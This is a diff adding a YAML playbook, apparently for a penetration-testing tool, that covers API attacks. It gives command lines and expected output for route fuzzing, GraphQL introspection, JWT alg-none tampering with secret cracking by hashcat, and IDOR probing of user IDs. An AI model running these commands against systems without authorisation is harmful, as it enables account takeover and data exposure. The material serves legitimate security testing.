@@ -1,0 +1,74 @@
+id: api-security
+title: API Security Testing (REST, GraphQL & JWT)
+category: web
+description: Comprehensive testing methodology for modern APIs including REST endpoints, GraphQL schema introspection, Broken Object Level Auth (BOLA/IDOR), Mass Assignment, JWT token tampering, and API fuzzing.
+triggers:
+  ports:
+    - 80
+    - 443
+    - 3000
+    - 5000
+    - 8000
+    - 8080
+    - 8443
+tags:
+  - api
+  - graphql
+  - jwt
+  - bola
+  - idor
+  - rest
+  - mass-assignment
+techniques:
+  - id: api-kiterunner-fuzzing
+    title: API Route Discovery via Kiterunner & FFUF
+    phase: reconnaissance
+    purpose: Discover hidden REST API routes, API version prefixes (/v1, /v2, /api/v3), Swagger documentation, and OpenAPI schemas.
+    commands:
+      - cmd: kr scan http://{{TARGET}}:{{PORT|80}}/ -w /usr/share/kiterunner/routes-large.kite --max-connection-per-host 20; ffuf -u http://{{TARGET}}:{{PORT|80}}/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api-endpoints.txt -mc 200,204,301,302,401,403
+    expectedOutput:
+      - '[200] http://{{TARGET}}:{{PORT|80}}/api/v1/users'
+      - '[200] http://{{TARGET}}:{{PORT|80}}/swagger/v1/swagger.json'
+    commonMistakes:
+      - Always test alternate API prefixes like /api, /rest, /graphql, /v1, /v2, /internal/api.
+    references:
+      - https://github.com/assetnote/kiterunner
+      - https://portswigger.net/web-security/api-testing
+  - id: api-graphql-introspection
+    title: GraphQL Schema Introspection & Query Harvesting
+    phase: enumeration
+    purpose: Query GraphQL endpoint for full schema definitions, available mutations, internal queries, and hidden administrative types.
+    commands:
+      - cmd: 'curl -s -X POST http://{{TARGET}}:{{PORT|80}}/graphql -H ''Content-Type: application/json'' -d ''{"query":"query { __schema { types { name fields { name } } } }"}'' | jq .'
+    expectedOutput:
+      - '{"data": {"__schema": {"types": [{"name": "User", "fields": [...]}]}}}'
+    commonMistakes:
+      - 'Try common GraphQL endpoints if /graphql fails: /api/graphql, /v1/graphql, /query, /api.'
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/graphql
+  - id: api-jwt-tampering-none-alg
+    title: JWT Algorithm None & Secret Key Cracking
+    phase: exploitation
+    purpose: Test JSON Web Tokens for alg none signature bypasses, weak HMAC secrets, and privilege claim tampering (role admin).
+    commands:
+      - cmd: jwt_tool {{JWT_TOKEN}} -X a; hashcat -m 16500 -a 0 '{{JWT_TOKEN}}' /usr/share/wordlists/rockyou.txt
+    expectedOutput:
+      - '[+] Vulnerability Found: alg: none accepted by server!'
+      - '{{JWT_TOKEN}}:secret123'
+    commonMistakes:
+      - 'When testing alg: none, try none, None, NONE, and nOnE with empty signature trailing dot (header.payload.).'
+    references:
+      - https://github.com/ticarpi/jwt_tool
+      - https://portswigger.net/web-security/jwt
+  - id: api-bola-idor-testing
+    title: Broken Object Level Authorization (BOLA / IDOR)
+    phase: exploitation
+    purpose: Test API resource identifiers (/api/v1/users/{id}, /api/v1/orders/{orderId}) with horizontal and vertical privilege escalation IDs.
+    commands:
+      - cmd: 'curl -s -H ''Authorization: Bearer {{AUTH_TOKEN}}'' http://{{TARGET}}:{{PORT|80}}/api/v1/users/1; curl -s -H ''Authorization: Bearer {{AUTH_TOKEN}}'' http://{{TARGET}}:{{PORT|80}}/api/v1/users/2'
+    expectedOutput:
+      - '{"id": 1, "username": "admin", "email": "admin@corp.local", "role": "superadmin"}'
+    commonMistakes:
+      - If integer IDs are rejected, test GUIDs, email addresses, or base64 decoded parameters.
+    references:
+      - https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/
